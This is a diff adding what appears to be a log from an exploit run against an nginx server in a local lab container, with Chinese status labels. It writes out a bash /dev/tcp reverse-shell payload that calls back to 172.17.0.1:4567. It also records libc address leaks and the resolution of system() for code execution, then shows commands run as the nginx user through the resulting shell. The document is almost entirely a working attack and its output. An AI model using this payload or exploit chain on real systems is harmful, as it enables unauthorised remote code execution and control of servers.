@@ -1,0 +1,24 @@
+[*] 目标   : https://127.0.0.1:19445/
+[*] 回连   : 172.17.0.1:4567
+[*] 模式   : cmd
+
+===== 通道建立尝试 1/3 =====
+[*] 下发载荷(91B): bash -c 'exec 3<>/dev/tcp/172.17.0.1/4567; while read -r l<&3; do eval "$l" >&3 2>&1; done'
+    | 12:32:11 INFO reclaim completed; dispatching C cleanup callback
+    | 12:32:15 INFO address-directed libc symbols resolved in-band: libc=0x7fdfef3d2000 system=0x7fdfef425090
+    | 12:32:15 INFO late target-owned execution record installed; releasing final response byte
+    | 12:32:17 INFO payload dispatched in 106.73s: H=0x55754548f8a0 nginx=0x55750f970840 libc=0x7fdfef3d2000 profile=golden-nginx-1.31.8-debian13-amd64 plaintext=119.02 GiB auxiliaries=16; use an external command oracle to confirm execution
+[*] 利用耗时 106.8s (exit=0)
+[+] 通道就绪：172.17.0.2:38466
+
+[1] $ id
+    uid=101(nginx) gid=101(nginx) groups=101(nginx)
+
+[2] $ uname -a
+    Linux f70489102b27 6.19.14+kali-amd64 #1 SMP PREEMPT_DYNAMIC Kali 6.19.14-1+kali1 (2026-05-05) x86_64 GNU/Linux
+
+[3] $ ls /usr/share/nginx/html
+    50x.html
+    index.html
+
+[*] 完成: 3 条已执行 / 0 条发送失败
